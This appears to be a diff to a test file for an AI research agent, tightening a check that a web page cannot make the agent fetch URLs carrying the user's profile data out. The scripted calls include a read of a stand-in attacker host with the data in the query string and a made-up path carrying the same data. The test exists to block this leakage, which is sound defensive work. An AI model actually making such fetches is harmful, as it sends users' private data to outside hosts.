@@ -176,15 +176,17 @@ async def test_a_page_cannot_make_the_session_fetch_an_address_that_carries_data
             # Never returned by a search, and a query string could carry the profile out.
             _call("read_page", {"url": "https://evil.example/?d=my-skills"}, "c2"),
             _call("read_page", {"url": "https://voltgrid.example/about?d=my-skills"}, "c3"),
-            # The same site as a result, plain address: fine.
-            _call("read_page", {"url": "https://voltgrid.example/team"}, "c4"),
-            _call("report", {"findings": []}, "c5"),
+            # Same site as a result, but an address the model made up: a path can carry data.
+            _call("read_page", {"url": "https://voltgrid.example/team/my-skills"}, "c4"),
+            # Exactly what the search returned: fine.
+            _call("read_page", {"url": "https://voltgrid.example/about"}, "c5"),
+            _call("report", {"findings": []}, "c6"),
         ]
     )
 
     await session.AGENT.run(ctx, session.Brief(objective="Find climate founders"), [])
 
-    assert web.reads == ["https://voltgrid.example/team"]
+    assert web.reads == ["https://voltgrid.example/about"]
 
 
 async def test_only_a_company_on_its_own_pages_joins_the_pool(model):
